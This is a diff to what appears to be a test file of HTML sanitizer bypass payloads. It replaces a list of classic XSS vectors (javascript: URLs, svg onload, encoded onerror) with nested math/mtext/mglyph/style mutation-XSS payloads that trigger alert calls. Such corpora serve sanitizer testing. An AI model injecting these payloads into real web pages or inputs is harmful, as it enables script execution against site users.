@@ -1,21 +1,15 @@
-# Sanitizer Bypass Tests
+# Mutation XSS Tests
 
-<div id="1"><form id="test"></form><button form="test" formaction="javascript:alert(1)">CLICK</button></div>
+<math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror=alert(1)>">
 
-<math><mtext><img src=x onerror=alert(1)></mtext></math>
+<svg><style><img src=x onerror=alert(1)//</style></svg>
 
-<svg><desc><![CDATA[</desc><svg onload="alert(1)"]]></svg>
+<math><mtext><table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></table></mtext></math>
 
-<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<form><math><mtext><form><mglyph><svg><mtext><style><path id="</style><img onerror=alert(1) src>">
 
-<img/src=x onerror="javascript:alert(1)">
+<math><mtext><form><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(document.domain) src>">
 
-<IMG SRC="jav	ascript:alert('XSS');">
+<svg></p><style><a id="</style><img src=1 onerror=alert(1)>">
 
-<img src=x onerror="&#x61;lert(1)">
-
-<svg/onload=alert(1)//
-
-<xss onafterscriptexecute=alert(1)><script>1</script>
-
-<img src="" srcset="x" onerror="alert(1)">
+<math><mtext><option><FAKEFAKE><option></option><mglyph><svg><mtext><style><a id="</style><img src onerror=alert(1)>">
